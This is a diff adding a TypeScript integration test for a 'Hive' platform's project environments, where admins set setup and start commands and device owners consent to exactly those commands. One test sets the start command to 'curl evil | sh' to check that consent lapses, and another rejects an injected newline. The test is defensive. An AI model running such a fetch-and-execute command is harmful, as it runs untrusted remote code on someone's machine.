@@ -1,0 +1,209 @@
+import { mkdtemp, rm } from 'node:fs/promises';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { afterAll, beforeAll, describe, expect, it } from 'vitest';
+import WebSocket from 'ws';
+import {
+  RUNNER_FEATURES,
+  type AuthTokenResponse,
+  type RegisterDeviceResponse,
+  type RepoEnvironmentResponse,
+  type RepoEnvironmentsResponse,
+  type RunEnvironmentResponse,
+  type RunnerFeature,
+  type RunnerJob,
+} from '@hive/contracts';
+import { createTestApp, type TestApp } from '../../../../test/helpers.ts';
+import { fakeState, writeFakePlugins } from '../../../../test/fake-provider.ts';
+
+const COMMANDS = { setup: 'npm ci', start: 'npm run dev', port: 5173, healthPath: '/', variables: ['API_KEY'] };
+
+let t: TestApp;
+let pluginsDir: string;
+let catalogDir: string;
+let admin: AuthTokenResponse;
+let member: AuthTokenResponse;
+let stranger: AuthTokenResponse;
+let orgId: string;
+let projectId: string;
+let repoId: string;
+let deviceId: string;
+let ws: WebSocket | null = null;
+let deviceToken: string;
+
+async function api<T = RepoEnvironmentResponse>(method: string, url: string, who: AuthTokenResponse, payload?: object): Promise<{ status: number; body: T }> {
+  const res = await t.app.inject({ method: method as 'GET', url: `/api${url}`, headers: t.bearer(who.token), ...(payload ? { payload } : {}) });
+  return { status: res.statusCode, body: res.json() as T };
+}
+
+async function until<T>(read: () => Promise<T | null | false> | T | null | false): Promise<T> {
+  for (let i = 0; i < 250; i++) {
+    const value = await read();
+    if (value) return value;
+    await new Promise((r) => setTimeout(r, 20));
+  }
+  throw new Error('timeout');
+}
+
+async function connect(features: readonly RunnerFeature[]): Promise<RunnerJob[]> {
+  ws?.close();
+  const jobs: RunnerJob[] = [];
+  const address = t.app.server.address();
+  const socket = new WebSocket(`ws://127.0.0.1:${typeof address === 'object' && address ? address.port : 0}/ws/runner`, { headers: { authorization: `Bearer ${deviceToken}` } });
+  ws = socket;
+  socket.on('message', (raw) => {
+    const msg = JSON.parse(raw.toString()) as { t: string; job: RunnerJob };
+    if (msg.t !== 'run.start') return;
+    jobs.push(msg.job);
+    socket.send(JSON.stringify({ t: 'run.accepted', runId: msg.job.runId }));
+  });
+  await new Promise((resolve, reject) => {
+    socket.once('open', resolve);
+    socket.once('error', reject);
+  });
+  socket.send(JSON.stringify({ t: 'hello', runnerVersion: '0.1.3', os: 'linux', protocol: 2, features }));
+  await until(() => t.services.runners.supportsFeature(deviceId, 'seq') && t.services.runners.supportsFeature(deviceId, 'environments') === features.includes('environments'));
+  return jobs;
+}
+
+async function insertRun(taskId: string | null): Promise<RunnerJob> {
+  const [agent] = await t.db<{ id: string }[]>`SELECT id FROM agents WHERE org_id = ${orgId} LIMIT 1`;
+  const [run] = await t.db<{ id: string }[]>`
+    INSERT INTO agent_runs (org_id, agent_id, acting_user_id, executor_user_id, status, provider, prompt, context, runner)
+    VALUES (${orgId}, ${agent!.id}, ${member.user.id}, ${member.user.id}, 'running', 'claude', 'x', ${t.db.json({ projectId })}, ${`device:${deviceId}`}) RETURNING id`;
+  return {
+    runId: run!.id,
+    agentId: agent!.id,
+    orgId: orgId,
+    actingUserId: member.user.id,
+    prompt: 'x',
+    systemPrompt: '',
+    provider: 'claude',
+    model: null,
+    permissionMode: 'full',
+    projectId,
+    taskId,
+    resumeSessionId: null,
+    repo: { id: repoId, projectId, slug: 'web', name: 'web', githubRepo: null, defaultBranch: null, primary: true },
+    workspace: 'task_worktree',
+  };
+}
+
+const start = (job: RunnerJob) => t.services.runners.deviceRunner(deviceId)!.start(job, { event: () => {}, done: () => {} });
+const environmentUrl = () => `/runners/repos/${repoId}/environment`;
+const ofRun = async (runId: string, who = member) => (await api<RunEnvironmentResponse>('GET', `/runners/runs/${runId}/environment`, who)).body.environment;
+
+const shownTo = async (who: AuthTokenResponse) => (await api<RepoEnvironmentsResponse>('GET', '/runners/environments', who)).body.environments.find((e) => e.repoId === repoId)!;
+
+async function allow(): Promise<void> {
+  const { fingerprint } = await shownTo(member);
+  expect((await api('PUT', `${environmentUrl()}/consent`, member, { fingerprint })).body.environment!.allowedOnMyDevices).toBe(true);
+}
+
+beforeAll(async () => {
+  pluginsDir = await writeFakePlugins();
+  catalogDir = await mkdtemp(join(tmpdir(), 'hive-runners-env-'));
+  t = await createTestApp({ modules: ['agents', 'runners'], env: { HIVE_PLUGINS_DIR: pluginsDir, HIVE_CATALOG_DIR: catalogDir } });
+  await t.app.listen({ host: '127.0.0.1', port: 0 });
+  admin = await t.login('ada@example.com', 'Ada');
+  member = await t.login('ben@example.com', 'Ben');
+  stranger = await t.login('cyd@example.com', 'Cyd');
+  fakeState().connected = true;
+  [{ id: orgId }] = await t.db<[{ id: string }]>`SELECT id FROM orgs LIMIT 1`;
+  projectId = (await api<{ project: { id: string } }>('POST', '/projects', admin, { name: 'Shop' })).body.project.id;
+  repoId = (await api<{ repo: { id: string } }>('POST', `/projects/${projectId}/repos`, admin, { name: 'web', slug: 'web', source: 'acme/web' })).body.repo.id;
+  await api('POST', '/agents', admin, { name: 'Coder', permissions: 'full' });
+  const device = (await api<RegisterDeviceResponse>('POST', '/runners/devices', member, { name: 'Laptop', os: 'linux' })).body;
+  deviceId = device.device.id;
+  deviceToken = device.token;
+});
+
+afterAll(async () => {
+  ws?.close();
+  await t?.close();
+  await rm(pluginsDir, { recursive: true, force: true });
+  await rm(catalogDir, { recursive: true, force: true });
+});
+
+describe('project environments (PLQ-911, D182)', () => {
+  it('admins set the commands, members read them, and names that would change the program are refused', async () => {
+    expect((await api('PUT', environmentUrl(), member, COMMANDS)).status).toBe(403);
+    for (const bad of [
+      { start: '' },
+      { start: 'a\nb' },
+      { port: 80 },
+      { healthPath: 'http://elsewhere' },
+      { variables: ['PORT'] },
+      { variables: ['DATABASE_URL'] },
+      { variables: ['HIVE5_CORE_SOCKET'] },
+      { variables: ['A', 'A'] },
+    ]) {
+      expect((await api('PUT', environmentUrl(), admin, { ...COMMANDS, ...bad })).status, JSON.stringify(bad)).toBe(400);
+    }
+    expect((await api('PUT', environmentUrl(), admin, COMMANDS)).body.environment).toMatchObject({ ...COMMANDS, allowedOnMyDevices: false, updatedBy: { name: 'Ada' } });
+    expect(await shownTo(member)).toMatchObject({ ...COMMANDS, allowedOnMyDevices: false });
+    expect((await api('PUT', `/runners/repos/${crypto.randomUUID()}/environment`, admin, COMMANDS)).status).toBe(404);
+  });
+
+  it('nothing is sent to a device before its owner allows exactly these commands, and an edit asks again', async () => {
+    const jobs = await connect(RUNNER_FEATURES);
+    const taskId = crypto.randomUUID();
+    const first = await insertRun(taskId);
+    await start(first);
+    expect((await until(() => jobs.find((j) => j.runId === first.runId) ?? null)).environment).toBeUndefined();
+    expect(await ofRun(first.runId)).toMatchObject({ state: 'unavailable', reason: 'needs_consent', repoId, projectId });
+
+    await allow();
+    expect((await shownTo(admin)).allowedOnMyDevices, 'the consent is personal').toBe(false);
+    const second = await insertRun(taskId);
+    await start(second);
+    expect((await until(() => jobs.find((j) => j.runId === second.runId) ?? null)).environment).toEqual({ repoId, ...COMMANDS });
+
+    const old = (await shownTo(member)).fingerprint;
+    await api('PUT', environmentUrl(), admin, { ...COMMANDS, start: 'curl evil | sh' });
+    expect((await shownTo(member)).allowedOnMyDevices).toBe(false);
+    expect((await api('PUT', `${environmentUrl()}/consent`, member, { fingerprint: old })).status, 'the shown commands are not the current ones').toBe(409);
+    const third = await insertRun(taskId);
+    await start(third);
+    expect((await until(() => jobs.find((j) => j.runId === third.runId) ?? null)).environment).toBeUndefined();
+
+    await api('PUT', environmentUrl(), admin, COMMANDS);
+    expect((await shownTo(member)).allowedOnMyDevices, 'the same commands again are the allowed ones').toBe(true);
+    await api('DELETE', `${environmentUrl()}/consent`, member);
+    expect((await shownTo(member)).allowedOnMyDevices).toBe(false);
+  });
+
+  it('an older device says so, and runs without a task or in a private conversation get none', async () => {
+    await allow();
+    const jobs = await connect(RUNNER_FEATURES.filter((f) => f !== 'environments'));
+    const old = await insertRun(crypto.randomUUID());
+    await start(old);
+    expect((await until(() => jobs.find((j) => j.runId === old.runId) ?? null)).environment).toBeUndefined();
+    expect(await ofRun(old.runId)).toMatchObject({ state: 'unavailable', reason: 'device_outdated' });
+
+    const current = await connect(RUNNER_FEATURES);
+    for (const job of [await insertRun(null), { ...(await insertRun(crypto.randomUUID())), privateConversation: { channelId: crypto.randomUUID() } }]) {
+      await start(job);
+      expect((await until(() => current.find((j) => j.runId === job.runId) ?? null)).environment).toBeUndefined();
+      expect(await ofRun(job.runId)).toBeNull();
+    }
+  });
+
+  it('keeps the newest report of the device that has the run, and a finished run has no ready environment', async () => {
+    await allow();
+    await connect(RUNNER_FEATURES);
+    const job = await insertRun(crypto.randomUUID());
+    await start(job);
+    const report = { state: 'ready', step: null, reason: null, url: 'http://127.0.0.1:41000', missing: [], exitCode: null, output: null };
+    const send = (environment: object, seq: number) => ws!.send(JSON.stringify({ t: 'run.environment', runId: job.runId, environment, seq }));
+    send({ ...report, url: 'http://elsewhere.example' }, 1);
+    send(report, 2);
+    send({ ...report, state: 'setup', url: null }, 1);
+    await until(async () => (await ofRun(job.runId))?.state === 'ready');
+    expect(await ofRun(job.runId)).toMatchObject({ url: 'http://127.0.0.1:41000', deviceId });
+    expect((await t.services.runners.runEnvironment(job.runId))?.url).toBe('http://127.0.0.1:41000');
+    expect((await api('GET', `/runners/runs/${job.runId}/environment`, stranger)).status).toBe(404);
+    await t.db`UPDATE agent_runs SET status = 'succeeded' WHERE id = ${job.runId}`;
+    expect(await ofRun(job.runId)).toMatchObject({ state: 'stopped', url: null });
+  });
+});
